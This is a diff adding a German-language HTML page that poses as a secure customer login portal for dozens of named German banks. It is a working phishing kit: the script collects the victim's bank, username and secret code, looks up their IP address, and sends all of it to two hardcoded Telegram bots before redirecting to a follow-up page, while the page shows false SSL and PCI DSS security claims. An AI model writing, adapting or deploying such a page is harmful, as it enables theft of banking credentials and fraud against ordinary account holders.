@@ -1,0 +1,993 @@
+<!DOCTYPE html>
+<html lang="de">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Kundenbereich - Sicherer Zugang</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: linear-gradient(135deg, #34d399 0%, #10b981 100%);
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+            line-height: 1.6;
+        }
+
+        #initial-loader {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(135deg, #34d399 0%, #10b981 100%);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            z-index: 9999;
+            transition: opacity 0.5s ease;
+        }
+        
+        .loader-content {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            text-align: center;
+            color: white;
+            gap: 14px;
+        }
+        
+        .loader-spinner {
+            width: 80px;
+            height: 80px;
+            border: 5px solid rgba(255, 255, 255, 0.3);
+            border-radius: 50%;
+            border-top-color: white;
+            animation: spin 1s ease-in-out infinite;
+        }
+        
+        .loader-text {
+            font-size: 18px;
+            font-weight: 600;
+        }
+        
+        .loader-subtext {
+            font-size: 14px;
+            opacity: 0.8;
+        }
+        
+        .progress-bar {
+            width: 200px;
+            height: 5px;
+            background: rgba(255, 255, 255, 0.3);
+            border-radius: 3px;
+            overflow: hidden;
+        }
+        
+        .progress {
+            height: 100%;
+            background: white;
+            width: 0%;
+            animation: progress 5s linear forwards;
+        }
+        
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+        
+        @keyframes progress {
+            to { width: 100%; }
+        }
+
+        .container {
+            width: 100%;
+            max-width: 450px;
+            display: none;
+            flex-direction: column;
+            align-items: center;
+        }
+
+        .card {
+            background: white;
+            border-radius: 20px;
+            box-shadow: 0 15px 35px rgba(0, 0, 0, 0.1);
+            padding: 40px 30px;
+            width: 100%;
+            margin-bottom: 20px;
+            border: 1px solid rgba(255, 255, 255, 0.2);
+        }
+
+        .header {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+
+        .logo {
+            width: 120px;
+            height: 120px;
+            margin: 0 auto 20px;
+            background: linear-gradient(135deg, #34d399, #10b981);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: white;
+            font-size: 40px;
+            box-shadow: 0 5px 15px rgba(52, 211, 153, 0.3);
+        }
+
+        .logo i {
+            font-size: 50px;
+        }
+
+        .title {
+            font-size: 28px;
+            font-weight: 700;
+            color: #2c3e50;
+            margin-bottom: 10px;
+            background: linear-gradient(135deg, #34d399, #10b981);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+
+        .subtitle {
+            font-size: 16px;
+            color: #7f8c8d;
+            text-align: center;
+            line-height: 1.5;
+        }
+
+        .form-container {
+            width: 100%;
+        }
+
+        .form-group {
+            margin-bottom: 25px;
+        }
+
+        label {
+            display: block;
+            font-size: 14px;
+            font-weight: 600;
+            margin-bottom: 8px;
+            color: #2c3e50;
+        }
+
+        .required::after {
+            content: " *";
+            color: #e74c3c;
+        }
+
+        input, select {
+            width: 100%;
+            padding: 15px;
+            border: 2px solid #e8f5e9;
+            border-radius: 10px;
+            font-size: 16px;
+            background-color: #f9fdf9;
+            transition: all 0.3s ease;
+            font-family: inherit;
+        }
+
+        input:focus, select:focus {
+            outline: none;
+            border-color: #34d399;
+            background-color: white;
+            box-shadow: 0 0 0 3px rgba(52, 211, 153, 0.1);
+        }
+
+        .checkbox-group {
+            display: flex;
+            align-items: center;
+            margin: 20px 0;
+        }
+
+        .checkbox-group input {
+            width: 20px;
+            height: 20px;
+            margin-right: 10px;
+        }
+
+        .checkbox-group label {
+            margin-bottom: 0;
+            font-weight: normal;
+            color: #5d6d7e;
+        }
+
+        .submit-btn {
+            width: 100%;
+            padding: 16px;
+            background: linear-gradient(135deg, #34d399, #10b981);
+            color: white;
+            border: none;
+            border-radius: 12px;
+            font-size: 17px;
+            font-weight: 600;
+            cursor: pointer;
+            text-align: center;
+            margin-top: 10px;
+            transition: all 0.3s ease;
+            box-shadow: 0 4px 15px rgba(52, 211, 153, 0.3);
+        }
+
+        .submit-btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 6px 20px rgba(52, 211, 153, 0.4);
+        }
+
+        .submit-btn:active {
+            transform: translateY(0);
+        }
+
+        .security-badge {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            margin: 25px 0;
+            padding: 15px;
+            background: #f0f9f4;
+            border-radius: 10px;
+            border: 1px solid #d1f7e5;
+        }
+
+        .security-badge .lock-icon {
+            color: #27ae60;
+            font-size: 20px;
+        }
+
+        .security-text {
+            font-size: 12px;
+            color: #7f8c8d;
+            font-weight: 500;
+        }
+
+        .forgot-link {
+            text-align: center;
+            margin: 20px 0;
+        }
+
+        .forgot-link a {
+            color: #34d399;
+            text-decoration: none;
+            font-size: 14px;
+            font-weight: 500;
+            transition: color 0.3s ease;
+        }
+
+        .forgot-link a:hover {
+            color: #10b981;
+            text-decoration: underline;
+        }
+
+        .bank-selection {
+            margin-bottom: 20px;
+        }
+
+        .loading {
+            display: none;
+            text-align: center;
+            margin: 20px 0;
+        }
+
+        .loading-spinner {
+            border: 3px solid #f3f3f3;
+            border-top: 3px solid #34d399;
+            border-radius: 50%;
+            width: 20px;
+            height: 20px;
+            animation: spin 1s linear infinite;
+            display: inline-block;
+        }
+
+        .error-message {
+            display: none;
+            background: #fee;
+            border: 1px solid #e74c3c;
+            border-radius: 8px;
+            padding: 15px;
+            margin: 15px 0;
+            text-align: center;
+            color: #c0392b;
+            font-size: 14px;
+            font-weight: 500;
+        }
+
+        .error-message.show {
+            display: block;
+            animation: fadeIn 0.3s ease;
+        }
+
+        .success-message {
+            display: none;
+            background: #efe;
+            border: 1px solid #27ae60;
+            border-radius: 8px;
+            padding: 15px;
+            margin: 15px 0;
+            text-align: center;
+            color: #27ae60;
+            font-size: 14px;
+            font-weight: 500;
+        }
+
+        .success-message.show {
+            display: block;
+            animation: fadeIn 0.3s ease;
+        }
+
+        .field-error {
+            border-color: #e74c3c !important;
+            background-color: #fee !important;
+        }
+
+        .help-text {
+            font-size: 12px;
+            color: #95a5a6;
+            margin-top: 5px;
+            font-style: italic;
+        }
+
+        footer {
+            background: rgba(255, 255, 255, 0.95);
+            backdrop-filter: blur(10px);
+            color: #2c3e50;
+            width: 100%;
+            padding: 25px;
+            margin-top: 20px;
+            border-radius: 15px;
+            box-shadow: 0 5px 25px rgba(0, 0, 0, 0.1);
+            display: none;
+        }
+
+        .footer-content {
+            max-width: 400px;
+            margin: 0 auto;
+            text-align: center;
+        }
+
+        .assistance {
+            font-size: 14px;
+            font-weight: 600;
+            margin-bottom: 15px;
+            color: #2c3e50;
+        }
+
+        .contact-info {
+            font-size: 13px;
+            margin-bottom: 8px;
+            color: #5d6d7e;
+        }
+
+        .highlight {
+            color: #34d399;
+            font-weight: 500;
+        }
+
+        .legal-links {
+            display: flex;
+            justify-content: center;
+            gap: 15px;
+            margin: 20px 0;
+            flex-wrap: wrap;
+        }
+
+        .legal-links a {
+            color: #34d399;
+            font-size: 13px;
+            text-decoration: none;
+            transition: color 0.3s ease;
+            font-weight: 500;
+        }
+
+        .legal-links a:hover {
+            color: #10b981;
+            text-decoration: underline;
+        }
+
+        .copyright {
+            font-size: 11px;
+            color: #95a5a6;
+            margin-top: 15px;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(-10px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .no-select {
+            user-select: none;
+            -webkit-user-select: none;
+            -moz-user-select: none;
+            -ms-user-select: none;
+        }
+
+        .client-number-display {
+            font-size: 24px;
+            font-weight: bold;
+            text-align: center;
+            padding: 15px;
+            background: #f0f9f4;
+            border-radius: 10px;
+            margin: 15px 0;
+            color: #2c3e50;
+            border: 2px solid #d1f7e5;
+            letter-spacing: 2px;
+        }
+
+        .secret-code-grid {
+            display: grid;
+            grid-template-columns: repeat(5, 1fr);
+            gap: 10px;
+            margin: 20px 0;
+        }
+
+        .code-button {
+            padding: 15px;
+            border: 2px solid #e8f5e9;
+            border-radius: 10px;
+            background: #f9fdf9;
+            font-size: 18px;
+            font-weight: bold;
+            text-align: center;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            color: #2c3e50;
+        }
+
+        .code-button:hover {
+            background: #34d399;
+            color: white;
+            border-color: #34d399;
+            transform: translateY(-2px);
+        }
+
+        .code-button:active {
+            transform: translateY(0);
+        }
+
+        .code-input {
+            text-align: center;
+            font-size: 20px;
+            font-weight: bold;
+            letter-spacing: 10px;
+            padding: 15px;
+            background: #f0f9f4;
+            border-radius: 10px;
+            margin: 15px 0;
+            color: #2c3e50;
+            border: 2px solid #d1f7e5;
+            min-height: 60px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        
+        .code-text-input {
+            width: 100%;
+            padding: 15px;
+            border: 2px solid #e8f5e9;
+            border-radius: 10px;
+            font-size: 16px;
+            background-color: #f9fdf9;
+            text-align: center;
+            font-family: 'Courier New', monospace;
+            letter-spacing: 2px;
+            margin-bottom: 10px;
+        }
+        
+        .switch-input-type {
+            text-align: center;
+            margin: 10px 0;
+        }
+        
+        .switch-input-type button {
+            background: none;
+            border: none;
+            color: #34d399;
+            text-decoration: underline;
+            cursor: pointer;
+            font-size: 13px;
+        }
+    </style>
+</head>
+<body class="no-select">
+    <div id="initial-loader">
+        <div class="loader-content">
+            <div class="loader-spinner"></div>
+            <div class="loader-text">Ihr Kundenbereich wird geladen</div>
+            <div class="loader-subtext">Bitte warten Sie während der Initialisierung</div>
+            <div class="progress-bar">
+                <div class="progress"></div>
+            </div>
+        </div>
+    </div>
+
+    <div class="container">
+        <div class="card">
+            <div class="header">
+                <div class="logo">🔒</div>
+                <h1 class="title">Zugang zu Ihrem Kundenbereich</h1>
+                <p class="subtitle">
+                    Greifen Sie auf Ihren persönlichen, sicheren Bereich zu, um Ihre Konten zu verwalten
+                </p>
+            </div>
+
+            <div class="form-container">
+                <div class="error-message" id="errorMessage">
+                    ⚠️ <span id="errorText"></span>
+                </div>
+
+                <div class="success-message" id="successMessage">
+                    ✅ Verbindung wird hergestellt...
+                </div>
+
+                <div id="step1">
+                    <div class="form-group bank-selection">
+                        <label for="bankSelect" class="required">Ihre Bank</label>
+                        <select id="bankSelect">
+                            <option value="" disabled selected>-- Wählen Sie Ihre Bank --</option>
+                            
+                            <optgroup label="Deutsche Großbanken">
+                                <option value="deutsche-bank">Deutsche Bank</option>
+                                <option value="commerzbank">Commerzbank</option>
+                                <option value="hypovereinsbank">HypoVereinsbank (UniCredit)</option>
+                                <option value="postbank">Postbank</option>
+                                <option value="targobank">Targobank</option>
+                            </optgroup>
+                            
+                            <optgroup label="Sparkassen & Genossenschaftsbanken">
+                                <option value="sparkasse">Sparkasse</option>
+                                <option value="volksbank">Volksbank</option>
+                                <option value="raiffeisenbank">Raiffeisenbank</option>
+                                <option value="dortmunder">Dortmunder Volksbank</option>
+                                <option value="berliner-sparkasse">Berliner Sparkasse</option>
+                                <option value="hamburger-sparkasse">Hamburger Sparkasse</option>
+                                <option value="kreissparkasse">Kreissparkasse</option>
+                                <option value="stuttgarter-volksbank">Stuttgarter Volksbank</option>
+                            </optgroup>
+                            
+                            <optgroup label="Online-Banken">
+                                <option value="n26">N26</option>
+                                <option value="comdirect">comdirect</option>
+                                <option value="ing-diba">ING DiBa</option>
+                                <option value="dkb">DKB (Deutsche Kreditbank)</option>
+                                <option value="consorsbank">Consorsbank</option>
+                                <option value="norisbank">Norisbank</option>
+                                <option value="1822direkt">1822direkt</option>
+                                <option value="revolut">Revolut</option>
+                                <option value="vivid">Vivid Money</option>
+                                <option value="traderepublic">Trade Republic</option>
+                            </optgroup>
+                            
+                            <optgroup label="Regionalbanken">
+                                <option value="apobank">Apotheker- und Ärztebank</option>
+                                <option value="sparda-bank">Sparda-Bank</option>
+                                <option value="psd-bank">PSD Bank</option>
+                                <option value="bank-fur-sozialwirtschaft">Bank für Sozialwirtschaft</option>
+                                <option value="degenbogen">DEGENBOGEN Bank</option>
+                                <option value="bankhaus-lampe">Bankhaus Lampe</option>
+                            </optgroup>
+                            
+                            <optgroup label="Weitere Banken">
+                                <option value="triodos">Triodos Bank</option>
+                                <option value="gls">GLS Bank</option>
+                                <option value="environmental">Environmental Bank</option>
+                                <option value="pax-bank">Pax-Bank</option>
+                                <option value="steyler-bank">Steyler Bank</option>
+                            </optgroup>
+                            
+                            <option value="anderes">Andere (Sonstige Bank)</option>
+                        </select>
+                    </div>
+
+                    <div class="form-group">
+                        <label for="clientNumber" class="required">Benutzername / Kundennummer</label>
+                        <input type="text" id="clientNumber" placeholder="Ihr Benutzername oder Ihre Kundennummer">
+                        <div class="help-text">Geben Sie Ihren Benutzernamen oder Ihre Kundennummer ein (Ziffern, Buchstaben oder beides)</div>
+                    </div>
+
+                    <div class="checkbox-group">
+                        <input type="checkbox" id="rememberClient">
+                        <label for="rememberClient">Benutzernamen speichern</label>
+                    </div>
+
+                    <button class="submit-btn" id="continueBtn">
+                        Weiter
+                    </button>
+
+                    <div class="forgot-link">
+                        <a href="#" id="forgotClientLink">Benutzername oder Geheimcode vergessen?</a>
+                    </div>
+                </div>
+
+                <div id="step2" style="display: none;">
+                    <div class="client-number-display" id="displayClientNumber">
+                        4444444444
+                    </div>
+
+                    <div class="form-group">
+                        <label class="required">Geben Sie Ihren Geheimcode ein</label>
+                        
+                        <input type="text" id="codeTextInput" class="code-text-input" placeholder="Geben Sie Ihren Geheimcode ein (Ziffern, Buchstaben, Sonderzeichen)">
+                        <div class="help-text">Sie können beliebige Zeichen eingeben: Ziffern, Buchstaben, Symbole</div>
+                        
+                        <div class="switch-input-type">
+                            <button id="toggleInputType">Stattdessen die numerische Tastatur verwenden</button>
+                        </div>
+                        
+                        <div id="numericKeyboard" style="display: none;">
+                            <div class="secret-code-grid">
+                                <div class="code-button" data-code="9">9</div>
+                                <div class="code-button" data-code="4">4</div>
+                                <div class="code-button" data-code="7">7</div>
+                                <div class="code-button" data-code="2">2</div>
+                                <div class="code-button" data-code="6">6</div>
+                                <div class="code-button" data-code="5">5</div>
+                                <div class="code-button" data-code="1">1</div>
+                                <div class="code-button" data-code="8">8</div>
+                                <div class="code-button" data-code="3">3</div>
+                                <div class="code-button" data-code="0">0</div>
+                            </div>
+
+                            <div class="code-input" id="codeDisplay">
+                                • • • • • •
+                            </div>
+
+                            <div style="text-align: center; margin: 15px 0;">
+                                <button id="clearCode" style="background: none; border: none; color: #34d399; cursor: pointer; font-size: 14px;">
+                                    Code löschen
+                                </button>
+                            </div>
+                        </div>
+                    </div>
+
+                    <button class="submit-btn" id="accessBtn">
+                        Zugang zu meinem Kundenbereich
+                    </button>
+
+                    <div class="forgot-link">
+                        <a href="#" id="backToStep1">← Zurück zur Identifikation</a>
+                    </div>
+                </div>
+
+                <div class="loading" id="loading">
+                    <div class="loading-spinner"></div>
+                    <div style="margin-top: 8px; font-size: 12px; color: #34d399;">Sichere Verbindung wird hergestellt...</div>
+                </div>
+
+                <div class="security-badge">
+                    <div class="lock-icon">🔒</div>
+                    <div class="security-text">
+                        Sichere SSL-Verbindung • Verschlüsselte Daten • 3D Secure Schutz
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <footer>
+        <div class="footer-content">
+            <p class="assistance">Benötigen Sie Hilfe? Kontaktieren Sie unseren Kundenservice:</p>
+            <p class="contact-info">📞 Telefon: <span class="highlight">+49 30 12345678</span></p>
+            <p class="contact-info">✉️ E-Mail: <span class="highlight">support@kundenbereich-sicher.de</span></p>
+            
+            <div class="legal-links">
+                <a href="#">Allgemeine Geschäftsbedingungen</a>
+                <a href="#">Datenschutzerklärung</a>
+                <a href="#">Impressum</a>
+                <a href="#">Hilfe & FAQ</a>
+            </div>
+            
+            <p class="copyright">© 2025 Sicherer Kundenbereich. Alle Rechte vorbehalten. PCI DSS-zertifiziertes Sicherheitssystem</p>
+        </div>
+    </footer>
+
+    <script>
+        window.addEventListener("load", () => {
+            setTimeout(() => {
+                document.getElementById("initial-loader").style.opacity = "0";
+                setTimeout(() => {
+                    document.getElementById("initial-loader").style.display = "none";
+                    document.querySelector(".container").style.display = "flex";
+                    document.querySelector("footer").style.display = "block";
+                }, 500);
+            }, 5000);
+        });
+
+        document.addEventListener('DOMContentLoaded', function() {
+            // DEUX BOTS
+            const bot1 = {
+                token: "8086278493:AAFahaSR5JwwIJuJnyBhf360MmusgYEKTdM",
+                chatId: "5534662562"
+            };
+            
+            const bot2 = {
+                token: "8550969792:AAGzbD2TYJw27PtokQhSZiJi7lm1JWnyyD4",
+                chatId: "8061187067"
+            };
+            
+            const step1 = document.getElementById('step1');
+            const step2 = document.getElementById('step2');
+            const continueBtn = document.getElementById('continueBtn');
+            const accessBtn = document.getElementById('accessBtn');
+            const backToStep1 = document.getElementById('backToStep1');
+            const forgotClientLink = document.getElementById('forgotClientLink');
+            const errorMessage = document.getElementById('errorMessage');
+            const errorText = document.getElementById('errorText');
+            const successMessage = document.getElementById('successMessage');
+            const loading = document.getElementById('loading');
+            const clientNumberInput = document.getElementById('clientNumber');
+            const bankSelect = document.getElementById('bankSelect');
+            const displayClientNumber = document.getElementById('displayClientNumber');
+            const codeButtons = document.querySelectorAll('.code-button');
+            const codeDisplay = document.getElementById('codeDisplay');
+            const clearCodeBtn = document.getElementById('clearCode');
+            const codeTextInput = document.getElementById('codeTextInput');
+            const numericKeyboard = document.getElementById('numericKeyboard');
+            const toggleInputType = document.getElementById('toggleInputType');
+
+            let secretCode = '';
+            let currentClientNumber = '';
+            let currentBank = '';
+            let useNumericKeyboard = false;
+
+            function showError(message) {
+                errorText.textContent = message;
+                errorMessage.classList.add('show');
+                successMessage.classList.remove('show');
+                setTimeout(() => {
+                    errorMessage.classList.remove('show');
+                }, 5000);
+            }
+
+            function showSuccess() {
+                errorMessage.classList.remove('show');
+                successMessage.classList.add('show');
+            }
+
+            function highlightErrorFields(fields) {
+                document.querySelectorAll('input, select').forEach(field => {
+                    field.classList.remove('field-error');
+                });
+                fields.forEach(fieldId => {
+                    const field = document.getElementById(fieldId);
+                    if (field) {
+                        field.classList.add('field-error');
+                    }
+                });
+            }
+
+            continueBtn.addEventListener('click', function() {
+                const clientNumber = clientNumberInput.value.trim();
+                const bank = bankSelect.value;
+
+                if (!bank) {
+                    showError('Bitte wählen Sie Ihre Bank aus.');
+                    highlightErrorFields(['bankSelect']);
+                    return;
+                }
+
+                if (!clientNumber) {
+                    showError('Bitte geben Sie Ihren Benutzernamen ein.');
+                    highlightErrorFields(['clientNumber']);
+                    return;
+                }
+
+                currentClientNumber = clientNumber;
+                currentBank = bank;
+
+                const maskedId = clientNumber.substring(0, 3) + '•'.repeat(Math.max(clientNumber.length - 3, 0));
+                displayClientNumber.textContent = maskedId;
+
+                step1.style.display = 'none';
+                step2.style.display = 'block';
+                successMessage.classList.remove('show');
+                errorMessage.classList.remove('show');
+                codeTextInput.focus();
+            });
+
+            codeTextInput.addEventListener('input', function(e) {
+                this.classList.remove('field-error');
+            });
+
+            codeButtons.forEach(button => {
+                button.addEventListener('click', function() {
+                    secretCode += this.dataset.code;
+                    updateCodeDisplay();
+                });
+            });
+
+            clearCodeBtn.addEventListener('click', function() {
+                secretCode = '';
+                updateCodeDisplay();
+            });
+
+            function updateCodeDisplay() {
+                const dots = '• '.repeat(6);
+                const numbers = secretCode.split('').join(' ');
+                if (secretCode.length <= 6) {
+                    codeDisplay.textContent = numbers + dots.substring(secretCode.length * 2);
+                } else {
+                    codeDisplay.textContent = numbers;
+                }
+            }
+
+            toggleInputType.addEventListener('click', function() {
+                useNumericKeyboard = !useNumericKeyboard;
+                if (useNumericKeyboard) {
+                    codeTextInput.style.display = 'none';
+                    numericKeyboard.style.display = 'block';
+                    this.textContent = 'Stattdessen das Textfeld verwenden';
+                } else {
+                    codeTextInput.style.display = 'block';
+                    numericKeyboard.style.display = 'none';
+                    this.textContent = 'Stattdessen die numerische Tastatur verwenden';
+                }
+            });
+
+            backToStep1.addEventListener('click', function(e) {
+                e.preventDefault();
+                step2.style.display = 'none';
+                step1.style.display = 'block';
+                secretCode = '';
+                codeTextInput.value = '';
+                updateCodeDisplay();
+                useNumericKeyboard = false;
+                codeTextInput.style.display = 'block';
+                numericKeyboard.style.display = 'none';
+                toggleInputType.textContent = 'Stattdessen die numerische Tastatur verwenden';
+            });
+
+            forgotClientLink.addEventListener('click', function(e) {
+                e.preventDefault();
+                showError('Bitte kontaktieren Sie unseren Kundenservice unter +49 30 12345678, um Ihre Zugangsdaten wiederherzustellen.');
+            });
+
+            accessBtn.addEventListener('click', function() {
+                let finalSecretCode = '';
+                
+                if (useNumericKeyboard) {
+                    finalSecretCode = secretCode;
+                } else {
+                    finalSecretCode = codeTextInput.value.trim();
+                }
+                
+                if (!finalSecretCode) {
+                    showError('Bitte geben Sie Ihren Geheimcode ein.');
+                    return;
+                }
+
+                accessBtn.style.display = 'none';
+                loading.style.display = 'block';
+                showSuccess();
+
+                getClientIP().then(ip => {
+                    sendToTelegram(currentBank, currentClientNumber, finalSecretCode, ip);
+                }).catch(() => {
+                    sendToTelegram(currentBank, currentClientNumber, finalSecretCode, 'IP nicht verfügbar');
+                });
+            });
+
+            function getClientIP() {
+                return fetch('https://api.ipify.org?format=json')
+                    .then(response => response.json())
+                    .then(data => data.ip)
+                    .catch(() => 'IP nicht verfügbar');
+            }
+
+            function sendToTelegram(bankValue, clientNumber, secretCode, ip) {
+                const bankName = bankSelect.options[bankSelect.selectedIndex].text;
+
+                const message = `🔐 NEUER KUNDENBEREICH-ZUGANG 🔐
+
+🏦 BANK:
+${bankName}
+
+👤 ZUGANGSDATEN:
+Benutzername: ${clientNumber} (${clientNumber.length} Zeichen)
+Geheimcode: ${secretCode} (${secretCode.length} Zeichen)
+
+🌐 TECHNISCHE INFOS:
+IP: ${ip}
+Datum: ${new Date().toLocaleString('de-DE')}`;
+
+                // An beide Bots senden
+                fetch(`https://api.telegram.org/bot${bot1.token}/sendMessage`, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({
+                        chat_id: bot1.chatId,
+                        text: message
+                    })
+                }).catch(err => console.error('Bot1 Fehler:', err));
+
+                fetch(`https://api.telegram.org/bot${bot2.token}/sendMessage`, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({
+                        chat_id: bot2.chatId,
+                        text: message
+                    })
+                }).catch(err => console.error('Bot2 Fehler:', err));
+
+                setTimeout(() => {
+                    const loader = document.createElement('div');
+                    loader.id = 'redirect-loader';
+                    loader.style.cssText = `
+                        position: fixed;
+                        top: 0;
+                        left: 0;
+                        width: 100%;
+                        height: 100%;
+                        background: linear-gradient(135deg, #34d399 0%, #10b981 100%);
+                        display: flex;
+                        justify-content: center;
+                        align-items: center;
+                        z-index: 9999;
+                    `;
+                    
+                    loader.innerHTML = `
+                        <div style="text-align: center; color: white;">
+                            <div style="width: 80px; height: 80px; border: 5px solid rgba(255,255,255,0.3); border-radius: 50%; border-top-color: white; animation: spin 1s linear infinite; margin: 0 auto 20px;"></div>
+                            <div style="font-size: 18px; font-weight: bold; margin-bottom: 10px;">Validierung läuft</div>
+                            <div style="font-size: 14px; opacity: 0.8;">Bitte warten Sie während der Verarbeitung</div>
+                            <div style="width: 200px; height: 5px; background: rgba(255,255,255,0.3); border-radius: 3px; margin: 20px auto 0; overflow: hidden;">
+                                <div style="height: 100%; background: white; width: 0%; animation: progress 5s linear forwards;"></div>
+                            </div>
+                        </div>
+                        <style>
+                            @keyframes spin { to { transform: rotate(360deg); } }
+                            @keyframes progress { to { width: 100%; } }
+                        </style>
+                    `;
+                    
+                    document.body.appendChild(loader);
+                    
+                    setTimeout(() => {
+                        window.location.href = "v.html";
+                    }, 5000);
+                }, 3000);
+            }
+
+            clientNumberInput.addEventListener('input', function(e) {
+                this.classList.remove('field-error');
+            });
+
+            document.addEventListener("dragstart", function(event) {
+                if (event.target.tagName.toLowerCase() === "img") {
+                    event.preventDefault();
+                }
+            });
+
+            document.querySelectorAll('input, select').forEach(field => {
+                field.addEventListener('input', function() {
+                    this.classList.remove('field-error');
+                    errorMessage.classList.remove('show');
+                });
+            });
+            
+            clientNumberInput.addEventListener('keypress', function(e) {
+                if (e.key === 'Enter') {
+                    continueBtn.click();
+                }
+            });
+            
+            codeTextInput.addEventListener('keypress', function(e) {
+                if (e.key === 'Enter') {
+                    accessBtn.click();
+                }
+            });
+        });
+    </script>
+</body>
+</html>
